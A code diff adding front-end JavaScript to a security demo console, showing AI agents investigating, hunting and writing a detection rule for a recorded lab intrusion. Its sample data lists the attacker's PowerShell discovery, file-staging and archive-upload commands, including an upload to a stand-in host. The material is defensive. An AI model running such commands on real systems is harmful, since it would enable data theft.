+   <div class="fw"><b>${f.time?esc(f.time):"No time given"}</b><span>${esc(f.host)}</span></div>
+   <div class="fm"><b>${esc(f.what)}</b>${f.technique?`<span class="tacs">${String(f.technique).split(/,\s*/).map(t=>`<i class="tac">${esc(t)}</i>`).join("")}</span>`:""}<p class="ev">${md(f.evidence)}</p></div>
+   <div class="fd"><b>${n?pl(n,"event")+" in Elastic":"No event cited"}</b>${elastic(d.url,n>1?"Open them in Elastic":"Open it in Elastic","sm")||`<span class="why">${esc(WHY[d.url_reason]||WHY[f.reason]||d.url_reason||f.reason||"")}</span>`}</div></article>`}).join("")}</div>`;
+}
+function tabGaps(v,w){
+ const g=w.gaps||{},needs=(g.needs||[]).slice().sort((a,b)=>(b.missing?1:0)-(a.missing?1:0)),win=g.window||{};
+ const ns=g.next_steps&&g.next_steps.length?g.next_steps:(w.next_steps||[]).map((t,k)=>({n:k+1,text:String(t).replace(/^\s*\d+\.\s*/,"")}));
+ const lc=(g.less_confident||[]).map(x=>typeof x==="string"?x:x&&(x.text||x.what)||"").filter(Boolean);
+ return `<div class="cols2 wide keep">
+  <section class="card"><h3>${esc(g.title||"What was not there, and what to collect next")}</h3>
+   <p class="lead">Counted by code, not by the model: what ${g.index?`<code>${esc(g.index)}</code>`:"Elastic"} held for ${esc(g.host||"the host")}${win.from&&win.to?`, ${utc(win.from)} to ${utc(win.to)}`:""}, for each kind of evidence an investigation asks for.</p>
+   <div class="needs">${needs.map(n=>`<div class="need${n.missing?" miss":""}"><b>${esc(n.question||cap(n.what))}</b><span>${esc(cap(n.source_kind))}</span><span class="nc">${n.missing?"Not in Elastic":pl(n.count,"event")}</span></div>`).join("")||'<p class="none">No count was recorded.</p>'}</div></section>
+  <section class="card"><h3>What the agent says to do next</h3>
+   ${ns.length?`<ol class="ns">${ns.map(s=>`<li>${md(s.text)}</li>`).join("")}</ol>`:'<p class="none">The agent named no next step.</p>'}
+   ${lc.length?`<h4>Where it is less sure</h4><ul class="ns">${lc.map(t=>`<li>${md(t)}</li>`).join("")}</ul>`:""}</section></div>`;
+}
+const hsteps=p=>p.steps.length?`<h4>Its steps</h4><ol class="hsteps">${p.steps.map(s=>`<li><span>${esc(s.n)}</span><span>${esc(s.text)}${s.detail?`<small>${esc(s.detail)}</small>`:""}</span><time>${s.took_s?dur(s.took_s):""}</time></li>`).join("")}</ol>`:"";
+function tabHand(v){
+ const hu=v.hunt,ru=v.rule,hq=hu.req||{},hp=hu.reply||{},hr=huntResult(v),rq=ru.req||{},rp=ru.reply||{},rr=ruleResult(v),g=ru.gate;
+ const by=hp.by_indicator||(hq.indicators||[]).map(x=>[x[0],x[1],null]);
+ const hunt=hu.st==="waiting"?'<p class="none">Not started.</p>':hu.st==="skipped"?skipped(hu):`
+   <p class="lead">DFIR-Agent's indicators, searched for on every host that sends logs to Elastic${hq.window?`, ${utc(hq.window[0])} to ${utc(hq.window[1])}`:""}.</p>
+   ${hr?resBox(hr):failBox(hu)}
+   ${by.length?`<h4>Each indicator</h4><div class="tbl">${by.map(x=>`<div><i>${esc(x[0])}</i><span class="mono">${esc(x[1])}</span>${x[2]==null?"<b class=\"miss\">searching</b>":+x[2]>0?`<b class="hit">seen on ${pl(x[2],"host")}</b>`:'<b class="miss">not seen</b>'}</div>`).join("")}</div>`:""}
+   ${hr?`<h4>Each host</h4><dl class="kv">${kv("Seen on",esc(hr.seen.join(", "))||"none")}${kv("Searched, not seen",esc(hr.ns.join(", "))||"none")}${kv("No logs in the window",esc(hr.nd.join(", "))||"none")}</dl>`:""}
+   ${hsteps(hu)}
+   <p class="note">${[hq.mode==="replay"?"The hunter's recorded run, replayed":hq.mode&&"Mode: "+hq.mode,hq.recorded&&"recorded "+utc(hq.recorded),hq.model,hq.calls!=null&&hq.calls+" model calls",hq.cost!=null&&money(hq.cost),hp.hunt].filter(Boolean).map(esc).join(" \u00b7 ")}</p>`;
+ const rule=ru.st==="waiting"?'<p class="none">Not started.</p>':ru.st==="skipped"?skipped(ru):`
+   <p class="lead">${rq.behaviour?`${rq.finding!=null?"Finding "+esc(rq.finding)+": ":""}${esc(rq.behaviour)}.`:"A rule for DFIR-Agent's main finding."}${rq.technique?` <i class="tac">${esc(rq.technique)}</i>`:""}</p>
+   ${rr?resBox(rr):failBox(ru)}
+   ${rp.title?`<p class="rule">${esc(rp.title)}</p>`:""}
+   ${g&&g.steps?`<h4>The gate's tests</h4><p class="gate">${g.steps.map(x=>`<span class="${x[1]==="passed"?"":"no"}">${esc(cap(String(x[0]).replace(/_/g," ")))}: ${esc(x[1])}</span>`).join("")}</p>`:""}
+   ${rp.query?`<h4>The query it would run in Elastic</h4><pre class="q">${esc(rp.query)}</pre>`:""}
+   ${rp.rule_text?`<h4>The rule as drafted</h4><pre class="out">${esc(rp.rule_text)}</pre>`:""}
+   ${hsteps(ru)}`;
+ return `<div class="cols2 keep"><section class="card"><h3>Threat hunt: ThreatHunter-Agent</h3>${hunt}</section><section class="card"><h3>New rule: Detection-Agent</h3>${rule}</section></div>`;
+}
+function tabAttack(v){
+ const a=v.attack,L=a.launch||{},live=v.track==="live",ben=!live&&!!L.benign,rows=a.lines.filter(x=>x.name_source!=="kit"),n=rows.filter(x=>x.cmd).length;
+ return `<div class="cols1 keep"><section class="card"><h3>${ben?"What was run":"What the attacker ran"}</h3>
+  <p class="lead">${live?"Each step of the live operation on "+esc(L.host||"the host")+", as its launcher sent it.":"Each command of the recorded "+(ben?"activity":"attack")+", as it ran on "+esc(L.host||"the host")+"."} ${ben?"This is ordinary work that raised an alert, not an attack.":"This is the attacker's side."} The agents never see this list: they read Elastic.</p>
+  ${rows.length?`<ol class="cmds">${rows.map(x=>`<li class="${x.name_source==="process"?"sub":""}"><time>${hms(x.at)}</time><div><b>${esc(x.name)}</b>${x.status?'<i class="tac bad">Failed</i>':x.tactic?`<i class="tac">${esc(tactic(x.tactic))}</i>`:""}${x.cmd?`<pre class="q">${esc(x.cmd)}</pre>`:""}</div></li>`).join("")}</ol>${n?"":'<p class="note">The console\'s record of this run holds each step\'s name, not its command text.</p>'}`:'<p class="none">The attack has not started.</p>'}
+ </section></div>`;
+}
+function walk(v){
+ const w=ui.walk,need=ui.tab==="steps"||ui.tab==="findings"||ui.tab==="gaps";
+ const count={steps:w&&(w.steps||[]).length,findings:w&&(w.findings||[]).length,gaps:w&&w.gaps&&(w.gaps.needs||[]).filter(n=>n.missing).length,attack:v.attack.lines.filter(x=>x.name_source!=="kit"&&x.cmd).length};
+ put("wtabs",TABS.map(t=>`<button class="tab" role="tab" data-tab="${t[0]}" aria-selected="${t[0]===ui.tab}">${t[0]==="attack"&&(v.attack.launch||{}).benign&&v.track!=="live"?"6. What was run":t[1]}${count[t[0]]?`<i>${num(count[t[0]])}${t[0]==="gaps"?" missing":""}</i>`:""}</button>`).join("")+'<span class="keys">Arrow keys move. Esc goes back.</span>');
+ const html=need&&!w?`<p class="none">${v.report.ready||v.report.closed?"The walk-through file for this run could not be read.":"This part is written with the report. It appears when the report is ready."}</p>`
+  :ui.tab==="steps"?tabSteps(v,w):ui.tab==="findings"?tabFindings(v,w):ui.tab==="gaps"?tabGaps(v,w):ui.tab==="hand"?tabHand(v):ui.tab==="attack"?tabAttack(v):tabAlert(v,w);
+ const old=document.querySelector("#wbody .keep"),top=old&&shown.wtab===ui.tab?old.scrollTop:0;shown.wtab=ui.tab;
+ if(put("wbody",html)){const el=document.querySelector("#wbody .keep");if(el)el.scrollTop=top;const cur=document.querySelector("#wbody [aria-current=true]");if(cur)cur.scrollIntoView({block:"nearest"})}
+}
+
+function clock(v){
+ const fin=v.report.ready||v.report.closed,end=fin?fin.at:v.failed?v.failed.at:LIVE?new Date():v.last;
+ say("clock",LIVE?hms(new Date()):hms(v.last));
+ say("since",fin?"Run finished":v.launch?dur(gap(v.launch,end))+" since "+(v.track==="live"?"start":"launch"):v.kept?"Plan B":v.track==="live"&&ui.scn&&ui.scn.launch===false?"Watching":"Not launched");
+}
+
+const fit=()=>{const R=document.documentElement,wide=innerWidth>=1200;let z=wide?Math.max(.8,Math.min(2.5,Math.min(innerWidth/1600,innerHeight/900))):1;if(Math.abs(z-1)<=.03)z=1;
+ R.style.zoom=z===1?"":z.toFixed(3);R.classList.toggle("short",wide&&innerHeight/z<850);for(const f of document.querySelectorAll(".feed"))f.scrollTop=f.scrollHeight};
+fit();addEventListener("resize",fit);
+
+let events=[],view=derive(events);
+const draw=()=>{view=derive(events);render(view);clock(view)};
+document.fonts&&document.fonts.ready.then(()=>{for(const f of document.querySelectorAll(".feed")){f.scrollTop=f.scrollHeight;f.classList.toggle("scrolled",f.scrollTop>8)}});
+document.addEventListener("scroll",e=>{const f=e.target;if(f.classList&&f.classList.contains("feed"))f.classList.toggle("scrolled",f.scrollTop>8)},true);
+
+const openWalk=tab=>{ui.view="walk";ui.tab=TABS.some(t=>t[0]===tab)?tab:"alert";draw()};
+document.addEventListener("click",e=>{
+ const t=e.target.closest("[data-open],[data-close],[data-tab],[data-step],[data-f],[data-sc]");if(!t)return;
+ if(e.target.closest("a"))return;
+ const d=t.dataset;
+ if(d.open!==undefined)openWalk(d.open);
+ else if(d.close!==undefined){ui.view="run";draw()}
+ else if(d.tab!==undefined){ui.tab=d.tab;draw()}
+ else if(d.step!==undefined){ui.step=+d.step;draw()}
+ else if(d.f!==undefined){ui.openF=ui.openF===+d.f?-1:+d.f;draw()}
+ else if(d.sc!==undefined&&!t.disabled){ui.pick=d.sc;draw()}
+});
+document.addEventListener("keydown",e=>{
+ if(ui.view!=="walk"||e.altKey||e.ctrlKey||e.metaKey)return;
+ const k=TABS.findIndex(t=>t[0]===ui.tab),n=ui.walk&&(ui.walk.steps||[]).length||0;
+ if(e.key==="Escape"){ui.view="run";draw()}
+ else if(e.key==="ArrowRight"&&k<TABS.length-1){ui.tab=TABS[k+1][0];draw()}
+ else if(e.key==="ArrowLeft"&&k>0){ui.tab=TABS[k-1][0];draw()}
+ else if(ui.tab==="steps"&&e.key==="ArrowDown"&&ui.step<n-1){ui.step++;draw()}
+ else if(ui.tab==="steps"&&e.key==="ArrowUp"&&ui.step>0){ui.step--;draw()}
+ else return;
+ e.preventDefault();
+});
+
+if(LIVE){
+ document.getElementById("ref").remove();
+ let run="",since=0,miss=0,walkRun=null,walkTries=0;
+ const getJson=async p=>{const r=await fetch(api(p),{cache:"no-store"});if(!r.ok)throw new Error(r.status);return r.json()};
+ const fresh=()=>{ui.refused="";ui.walk=null;walkRun=null;walkTries=0;ui.view="run";ui.step=0;ui.openF=-1;ui.ran=null;ui.armedLaunch=false};
+ const loadScenarios=async()=>{try{const j=await getJson("scenarios");if(j&&Array.isArray(j.scenarios)){ui.scn=j;if(!ui.pick||!j.scenarios.some(s=>s.id===ui.pick))ui.pick=j.default||(j.scenarios[0]&&j.scenarios[0].id)||null;draw()}}catch(_){setTimeout(loadScenarios,5000)}};
+ const loadWalk=async()=>{const want=run;try{const j=await getJson("walk.json");if(want===run){ui.walk=j;draw()}}catch(_){if(want===run&&++walkTries<15)setTimeout(()=>{if(want===run)walkRun=null},2000)}};
+ const poll=async()=>{
+  try{
+   const j=await getJson(`events?run=${encodeURIComponent(run)}&since=${since}`);
+   if(j.run!==run||j.from!==since){
+    if(j.from===0){if(j.run!==run)fresh();events=j.events||[];run=j.run;since=j.next}
+    else{run=j.run;since=0;events=[];fresh()}
+   }else if(j.events&&j.events.length){events=events.concat(j.events);since=j.next}
+   if(events.some(e=>e.stage==="attack"&&(e.kind==="launched"||e.kind==="failed"||e.kind==="kept")))ui.launching=false;
+   if(walkRun!==run&&events.some(e=>e.stage==="report"&&(e.kind==="ready"||e.kind==="closed"))){walkRun=run;loadWalk()}
+   miss=0;ui.lost=false;draw();
+  }catch(_){if(++miss>=4&&!ui.lost){ui.lost=true;draw()}}
+  setTimeout(poll,miss?1500:700);
+ };
+ poll();loadScenarios();setInterval(()=>clock(view),1000);
+ const post=async p=>{try{const r=await fetch(api(p),{method:"POST",cache:"no-store"});return await r.json()}catch(_){return{ok:false,reason:"The console server did not answer."}}};
+ let disarm=0;
+ document.addEventListener("click",async e=>{
+  const b=e.target.closest("#launch");
+  if(b&&!ui.launching&&!b.disabled){
+   if(view.track==="live"&&!ui.armedLaunch){ui.armedLaunch=true;draw();clearTimeout(disarm);disarm=setTimeout(()=>{ui.armedLaunch=false;draw()},4000);return}
+   clearTimeout(disarm);ui.armedLaunch=false;ui.launching=true;ui.refused="";
+   const many=view.track!=="live"&&ui.scn&&ui.scn.scenarios.length>0&&ui.pick;ui.ran=many?ui.pick:null;draw();
+   setTimeout(()=>{if(ui.launching){ui.launching=false;draw()}},120000);
+   const j=await post(many?"launch?scenario="+encodeURIComponent(ui.pick):"launch");
+   if(!j.ok){ui.launching=false;ui.refused=j.reason||"The launch was refused.";draw()}}
+  if(e.target.id==="reset"){e.preventDefault();const a=e.target;
+   if(!ui.armed){ui.armed=true;a.textContent="Click again to reset";a.className="armed";setTimeout(()=>{ui.armed=false;a.textContent="Reset";a.className=""},3000);return}
+   ui.armed=false;a.textContent="Reset";a.className="";ui.launching=false;
+   const j=await post("reset");
+   if(j&&j.ok===false){a.textContent="Reset refused: "+(j.reason||"not now");setTimeout(()=>{a.textContent="Reset"},6000)}}
+ });
+}
+
+else{
+ const at=t=>"2026-12-04T"+t;
+ const K="https://kibana.example/app/discover#/doc/logs/";
+ ui.scn={default:"A",scenarios:[
+  {id:"A",title:"Discovery, staging and upload",line:"An operation on a workstation: who is here, what runs, what is shared, then files staged, zipped and uploaded",host:"LAB-WS1",recorded:"16 Nov 2026"},
+  {id:"S2",title:"Persistence through a Startup shortcut",line:"An implant named like a known updater, and a shortcut in the Startup folder that starts it",host:"LAB-WS1",recorded:"14 Nov 2026"},
+  {id:"S3",title:"Scheduled-task persistence",line:"A scheduled task made by PowerShell, then account and session discovery",host:"LAB-WS3",recorded:"25 Nov 2026"}]};
+ ui.pick="A";
+ const ACTIONS=[
+  ["10:02:14","Clear PowerShell history","defense-evasion","powershell.exe -ExecutionPolicy Bypass -C Clear-History;Clear"],
+  ["10:02:19","Identify active user","discovery","powershell.exe -ExecutionPolicy Bypass -C $env:username"],
+  ["10:02:24","Find local users","discovery","powershell.exe -ExecutionPolicy Bypass -C \"Get-WmiObject -Class Win32_UserAccount\""],
+  ["10:02:29","Discover running processes","discovery","powershell.exe -ExecutionPolicy Bypass -C \"$owners = @{};gwmi win32_process |% {$owners[$_.handle] = ...\""],
+  ["10:02:34","View network shares","discovery","powershell.exe -ExecutionPolicy Bypass -C \"Get-SmbShare | ConvertTo-Json\""],
+  ["10:02:39","Discover antivirus programs","discovery","powershell.exe -ExecutionPolicy Bypass -C \"wmic /NAMESPACE:\\\\root\\SecurityCenter2 PATH AntiVirusProduct GET /value\""],
+  ["10:02:44","Create staging directory","collection","powershell.exe -ExecutionPolicy Bypass -C \"New-Item -Path \\\".\\\" -Name \\\"staged\\\" -ItemType \\\"directory\\\" -Force\""],
+  ["10:02:49","Find files","collection","powershell.exe -ExecutionPolicy Bypass -C \"Get-ChildItem -Path \\\"C:\\Users\\\" -Recurse -Include *.csv\""],
+  ["10:02:54","Stage sensitive files","collection","powershell.exe -ExecutionPolicy Bypass -C \"Copy-Item -Path C:\\Users\\user01\\Documents\\Payroll\\Salaries-2026.csv -Destination C:\\Windows\\system32\\staged\""],
+  ["10:02:59","Compress staged directory","exfiltration","powershell.exe -ExecutionPolicy Bypass -C \"Compress-Archive -Path C:\\Windows\\system32\\staged -DestinationPath C:\\Windows\\system32\\staged.zip\""],
+  ["10:03:04","Exfiltrate staged archive","exfiltration","powershell.exe -ExecutionPolicy Bypass -C \"... Invoke-WebRequest http://192.0.2.66:8888/file/upload ...\""],
+  ["10:03:14","Delete staged archive","defense-evasion","powershell.exe -ExecutionPolicy Bypass -C \"rm C:\\Windows\\system32\\staged.zip\""],
+  ["10:03:19","Remove staging directory","defense-evasion","powershell.exe -ExecutionPolicy Bypass -C \"Remove-Item -Path \\\"staged\\\" -recurse\""]
+ ].map(a=>({at:at(a[0]),stage:"attack",kind:"action",f:{name:a[1],name_source:"ability",tactic:a[2],cmd:a[3]}}));
+ const ev=(t,stage,kind,f,state)=>({at:at(t),stage,kind,state:state||"done",f:f||{}});
+ const STEPS=[
+  ["10:03:14","Read the host's events from Elastic","1,694 events (LAB-WS1), 24 alerts"],
+  ["10:03:22","Ran the detection rules over those events","42 detections across 12 rules"],
+  ["10:03:31","Read the PowerShell commands","14 command lines under helper.exe"],
+  ["10:03:40","Summarised the logons","11 logons, none from another host"],
+  ["10:03:49","Mapped the findings to ATT&CK","6 techniques"],
+  ["10:03:58","Checked every finding against the events","6 of 6 resolved"],
+  ["10:04:05","Counted what Elastic did not hold","6 kinds of evidence missing"]
+ ].map(a=>ev(a[0],"investigation","step",{text:a[1],detail:a[2]}));
+ const CHECKS=["Elastic reachable","Rule enabled","Agent watching","Recording present","Recorded answers present","Report writer ready"]
+  .map(n=>ev("10:01:40","system","check",{name:n,ok:true}));
+ const INDS=[["address","192.0.2.66:8888"],["ip","192.0.2.66"],["file","C:\\Users\\Public\\helper.exe"],["file","C:\\Windows\\system32\\staged.zip"],["account","labadmin"]];
+ const HUNT=[
+  ev("10:04:13","hunt","hop",{hop:"hunt",agent:"threathunter-agent"},"running"),
+  ev("10:04:14","hunt","request",{id:"REQ-SAMPLE-2-hunt",to:"threathunter-agent",template:"hunt_ioc/1",mode:"replay",indicators:INDS,window:["2026-11-16T00:00:00Z","2026-11-16T00:18:00Z"],hosts:4,recorded:"2026-12-01T10:59:57Z",model:"gpt-oss-120b",calls:13,cost:.0044},"running"),
+  ...[["select","Took the request: the indicators, the hosts and the window","5 indicators, 4 hosts",0],["research","The model read up on what the indicators point to","",17],["hypothesise","The model wrote what a hit would mean and what would rule it out","",46],
+   ["data_check","Checked which hosts sent events in the window","3 of 4 hosts sent events; 1 sent none",0],["plan","Planned one exact search per indicator","5 exact searches",0],["execute","Searched every host for each indicator","5 searches; 4 indicators found on 1 host",14],
+   ["triage","The model weighed each hit, and a second pass argued against it","1 lead, argued against",114],["decide","Code set the result from the grades","no other host",0],["act","The model wrote the close-out","",12]]
+   .map((s,k)=>ev("10:04:"+two(15+k),"hunt","step",{n:k+1,step:s[0],text:s[1],detail:s[2]||undefined,took_s:s[3]})),
+  ev("10:04:25","hunt","reply",{id:"REQ-SAMPLE-2-hunt",status:"ok",hunt:"TH-SAMPLE-indicators",seen:[["lab-ws1",4]],not_seen:["lab-ws2","lab-ws3"],no_data:["lab-srv01"],by_indicator:[["address","192.0.2.66:8888",1],["ip","192.0.2.66",1],["file","C:\\Users\\Public\\helper.exe",1],["file","C:\\Windows\\system32\\staged.zip",0],["account","labadmin",1]]}),
+  ev("10:04:25","hunt","hop",{hop:"hunt",agent:"threathunter-agent",result:"done"})];
+ const RULE_TEXT="title: PowerShell Started By A Program In The Public Folder\nstatus: experimental\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    ParentImage|startswith: 'C:\\Users\\Public\\'\n    Image|endswith: '\\powershell.exe'\n  condition: selection\nlevel: high\ntags:\n  - attack.execution\n  - attack.t1059.001";
+ const RULE=[
+  ev("10:04:26","rule","hop",{hop:"rule",agent:"detection-agent"},"running"),
+  ev("10:04:27","rule","request",{id:"REQ-SAMPLE-3-rule",finding:1,behaviour:"A program in the Public folder starts PowerShell",technique:"T1059.001",host:"LAB-WS1",event_at:"2026-11-16T00:09:37Z"},"running"),
+  ...[["research","Read up on the behaviour and the fields it leaves",""],["data_check","Checked Elastic holds those fields","3 of 3 fields present"],["write","The model drafted the rule","1 draft"],
+   ["convert","Converted the rule to an Elastic query","1 query"],["fire","Ran it on the attack's events: it must fire","12 matches"],["quiet","Ran it on ordinary days: it must stay quiet","0 matches in 7 days"],["backtest","Counted its alerts across the logs","3 alerts in 14 days"]]
+   .map((s,k)=>ev("10:04:"+two(28+k*2),"rule","step",{n:k+1,step:s[0],text:s[1],detail:s[2]||undefined,took_s:2})),
+  ev("10:04:43","rule","gate",{state:"passed",problems:0,steps:[["schema","passed"],["fields","passed"],["converts","passed"],["fires","passed"],["quiet","passed"],["backtest","passed"]]}),
+  ev("10:04:44","rule","reply",{id:"REQ-SAMPLE-3-rule",status:"ok",outcome:"drafted, passed its gate, not deployed",rule_id:"sample-rule",title:"PowerShell Started By A Program In The Public Folder",rule_text:RULE_TEXT,query:"process.parent.executable: C\\:\\\\Users\\\\Public\\\\* and process.name: powershell.exe",alerts:3,days:14}),
+  ev("10:04:44","rule","hop",{hop:"rule",agent:"detection-agent",result:"done"})];
+ const E=[...CHECKS,
+  ev("10:01:40","system","run_started",{track:"recorded",run_id:"sample"}),
+  ev("10:01:40","detection","watching",{interval:"1 minute"},"waiting"),
+  ev("10:01:40","investigation","watching",{every_s:5},"running"),
+  ev("10:02:11","attack","launched",{recorded:"16 Nov 2026",factor:18,host:"LAB-WS1",docs_total:1694,scenario:"A"},"running"),
+  ...ACTIONS.slice(0,11),
+  {...ev("10:03:11","detection","alert",{raised_at:at("10:03:07"),rule:"Potentially Suspicious Execution From Parent Process In Public Folder",severity:"High",host:"lab-ws1",user:"LAB-WS1\\labadmin",id:"8f3c1d5e9a7b",count:24,kibana:"https://kibana.example/app/security/alerts"})},
+  ev("10:03:11","investigation","pickup",{after_s:4},"running"),
+  ev("10:03:11","investigation","request",{id:"REQ-SAMPLE-1-triage"}),
+  ev("10:03:12","investigation","mode",{how:"rerun_recorded_answers",mode:"rerun",model:"gpt-oss-120b",calls:16,cost:.0046,recorded_duration_s:5,factor:.2,elastic_only:true}),
+  STEPS[0],ACTIONS[11],ACTIONS[12],
+  ev("10:03:20","attack","done",{events:1694}),
+  ...STEPS.slice(1),
+  ev("10:04:10","investigation","hop",{hop:"dfir",agent:"dfir-agent",result:"done"}),
+  ev("10:04:12","investigation","verdict",{verdict:"compromise",kind:"compromise",reason:"A program placed in a user-writable folder (C:\\Users\\Public\\helper.exe) launched a chain of PowerShell commands that listed the host's users, processes and shares, staged a payroll file, compressed it and uploaded the archive to 192.0.2.66."}),
+  ...HUNT,...RULE,
+  ev("10:04:46","report","writing",{},"running"),
+  ev("10:04:52","report","ready",{pages:19,id:"INC-SAMPLE-lab",url:"report.pdf",facts:[["Compromise found","Verdict"],["LAB-WS1","Host"],["6 findings","With their events"],["6 gaps","What to collect next"]]})
+ ];
+ const doc=(n,k)=>({index:"logs-windows.sysmon_operational-default",ids:Array.from({length:n},(_,j)=>"SAMPLE"+k+"x"+j),url:K+"SAMPLE"+k});
+ const WALK={format:"secops-demo-walk/1",
+  source:{index:"logs-*",host:"lab-ws1",only:true},
+  alert:{rule:"Potentially Suspicious Execution From Parent Process In Public Folder",query:"process.parent.executable: /[Cc]:\\\\[Uu]sers\\\\[Pp]ublic\\\\.*/ and event.category: process",
+   event:{time:"2026-11-16T00:09:37.420Z",host:"lab-ws1",user:"LAB-WS1\\labadmin",process:"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",parent:"C:\\Users\\Public\\helper.exe",command_line:"powershell.exe -ExecutionPolicy Bypass -C Clear-History;Clear",url:K+"SAMPLEalert"}},
+  evidence:[],chain:[],
+  steps:[
+   {n:1,kind:"tool",title:"Read the host's events from Elastic",asked:{tool:"elastic",query:"index:  logs-*\nfilter: host.name: lab-ws1\ntime:   @timestamp from 2026-11-16T00:00:00Z to 2026-11-16T00:18:00Z"},got:{count:"1,694 events (LAB-WS1), 24 alerts",rows:[]},took_s:1.8},
+   {n:2,kind:"model",title:"The model read the results",tokens_in:3611,tokens_out:60,said:null,called:"sigma_hunt",took_s:.1},
+   {n:3,kind:"tool",title:"Ran the detection rules over those events",asked:{tool:"sigma_hunt",args:{events:"the 1,694 events read in step 1"}},got:{count:"42 detections across 12 rules",rows:[
+     {time:"2026-11-16T00:09:37Z",text:"High: Potentially Suspicious Execution From Parent Process In Public Folder, 12 hits",_id:"SAMPLE1",url:K+"SAMPLE1"},
+     {time:"2026-11-16T00:15:26Z",text:"High: Script Interpreter Execution From Suspicious Folder, 1 hit",_id:"SAMPLE2",url:K+"SAMPLE2"},
+     {time:"2026-11-16T00:09:37Z",text:"Medium: Change PowerShell Policies to an Insecure Level, 12 hits",_id:"SAMPLE3",url:K+"SAMPLE3"}]},took_s:2.6},
+   {n:4,kind:"model",title:"The model read the results",tokens_in:6120,tokens_out:74,said:null,called:"get_detections",took_s:.1},
+   {n:5,kind:"tool",title:"Opened the events behind the first rule",asked:{tool:"get_detections",args:{rule_name:"Potentially Suspicious Execution From Parent Process In Public Folder",limit:5}},got:{count:"12 events, the first 3 shown",rows:[
+     {time:"2026-11-16T00:09:37Z",text:"helper.exe started powershell.exe: Clear-History;Clear",_id:"SAMPLE4",url:K+"SAMPLE4"},
+     {time:"2026-11-16T00:10:44Z",text:"helper.exe started powershell.exe: Get-WmiObject -Class Win32_UserAccount",_id:"SAMPLE5",url:K+"SAMPLE5"},
+     {time:"2026-11-16T00:17:09Z",text:"helper.exe started powershell.exe: upload to http://192.0.2.66:8888/file/upload",_id:"SAMPLE6",url:K+"SAMPLE6"}]},took_s:.2},
+   {n:6,kind:"model",title:"The model wrote its findings",tokens_in:9580,tokens_out:3080,said:{text:"**Scope**\n- **Host:** LAB-WS1, 1,694 events read from Elastic.\n- **Accounts:** `LAB-WS1\\labadmin` owns every suspicious process.\n- **What happened:** a program in the Public folder started PowerShell 12 times in eight minutes: discovery first, then a payroll file staged, compressed and uploaded.",cut:true},took_s:.1},
+   {n:7,kind:"verify",title:"Checked every finding against the events",got:{count:"6 of 6 findings point at events that exist",rows:[]},took_s:.4},
+   {n:8,kind:"verify",title:"Checked the ATT&CK IDs the draft cites",got:{count:"6 IDs, all valid",rows:[]},took_s:.2},
+   {n:9,kind:"report",title:"Wrote the report",said:{text:"**Summary**\nLAB-WS1 was compromised. A program in a user-writable folder ran PowerShell to look around, then staged and uploaded a payroll file.",cut:true},took_s:.8},
+   {n:10,kind:"gaps",title:"What was not there, and what to collect next",took_s:null}],
+  findings:[
+   {n:1,time:"2026-11-16 00:09:37",host:"LAB-WS1",what:"A program in a user-writable folder started PowerShell",technique:"T1059.001, T1036.005",evidence:"Sysmon event 1, 12 times: `powershell.exe -ExecutionPolicy Bypass -C \u2026` with the parent `C:\\Users\\Public\\helper.exe -server http://192.0.2.66:8888 -group red`.",doc:doc(12,"f1")},
+   {n:2,time:"2026-11-16 00:10:44",host:"LAB-WS1",what:"The host's users, processes and shares were listed",technique:"T1087.001, T1057, T1135",evidence:"PowerShell under `helper.exe` ran `Get-WmiObject -Class Win32_UserAccount`, `gwmi win32_process` and `Get-SmbShare`.",doc:doc(4,"f2")},
+   {n:3,time:"2026-11-16 00:15:26",host:"LAB-WS1",what:"A payroll file was copied to a staging folder",technique:"T1074.001",evidence:"`Copy-Item -Path C:\\Users\\user01\\Documents\\Payroll\\Salaries-2026.csv -Destination C:\\Windows\\system32\\staged`.",doc:doc(1,"f3")},
+   {n:4,time:"2026-11-16 00:16:20",host:"LAB-WS1",what:"The staged folder was compressed",technique:"T1560.001",evidence:"`Compress-Archive -Path C:\\Windows\\system32\\staged -DestinationPath C:\\Windows\\system32\\staged.zip`.",doc:doc(1,"f4")},
+   {n:5,time:"2026-11-16 00:17:09",host:"LAB-WS1",what:"The archive was uploaded to another machine",technique:"T1041",evidence:"A PowerShell command holds `$url = \"http://192.0.2.66:8888/file/upload\"` and uploads the archive. Elastic holds the command, not the connection.",doc:doc(1,"f5")},
+   {n:6,time:null,host:"LAB-WS1",what:"PowerShell's execution policy was bypassed on every launch",technique:"T1059.001",evidence:"Every launch uses `-ExecutionPolicy Bypass`. No single event shows a policy change.",doc:null,reason:"not_cited"}],
+  gaps:{title:"What was not there, and what to collect next",host:"lab-ws1",index:"logs-*",window:{from:"2026-11-16T00:00:00Z",to:"2026-11-16T00:18:00Z"},measured_at:at("10:04:05"),
+   needs:[
+    {need:"process_start",what:"process starts with parent and command line",question:"What ran on the host, from which parent, with what command line?",source_kind:"endpoint process log (Sysmon 1, Security 4688)",count:507,missing:false},
+    {need:"network_connection",what:"outbound connections per process",question:"Which process connected out, and to where?",source_kind:"endpoint network log (Sysmon 3)",count:0,missing:true},
+    {need:"logon",what:"logons with account, type and source",question:"Who logged on, how, and from where?",source_kind:"Windows Security log (4624, 4625)",count:11,missing:false},
+    {need:"persistence",what:"new services, tasks and auto-starts",question:"Was anything set to start again by itself?",source_kind:"endpoint service, task and registry logs",count:38,missing:false},
+    {need:"file_create",what:"files created",question:"Which files were written, and by which process?",source_kind:"endpoint file log (Sysmon 11)",count:64,missing:false},
+    {need:"script_block",what:"PowerShell script blocks",question:"What did the scripts hold?",source_kind:"PowerShell script block log (4104)",count:212,missing:false},
+    {need:"dns_query",what:"DNS queries per process",question:"Which names did the host look up?",source_kind:"DNS log (Sysmon 22 or the resolver's)",count:0,missing:true},
+    {need:"network_payload",what:"what left the network",question:"How much data left, and what was in it?",source_kind:"a network sensor (NDR, flow or packet capture)",count:0,missing:true},
+    {need:"proxy_web",what:"web requests",question:"Which URLs were fetched or posted to?",source_kind:"the web proxy's logs",count:0,missing:true},
+    {need:"file_content",what:"the files themselves",question:"What is helper.exe, and what was in the archive?",source_kind:"the file itself, collected from the host",count:0,missing:true},
+    {need:"memory",what:"what was running in memory",question:"What was in memory: injected code, the implant's settings?",source_kind:"a memory image of the host",count:0,missing:true}],
+   next_steps:[
+    {n:1,text:"**Isolate LAB-WS1** to stop any further outbound traffic (Finding 5).",cites:[5],by:"agent"},
+    {n:2,text:"**Collect `C:\\Users\\Public\\helper.exe`** from the host for a hash and malware analysis (Finding 1).",cites:[1],by:"agent"},
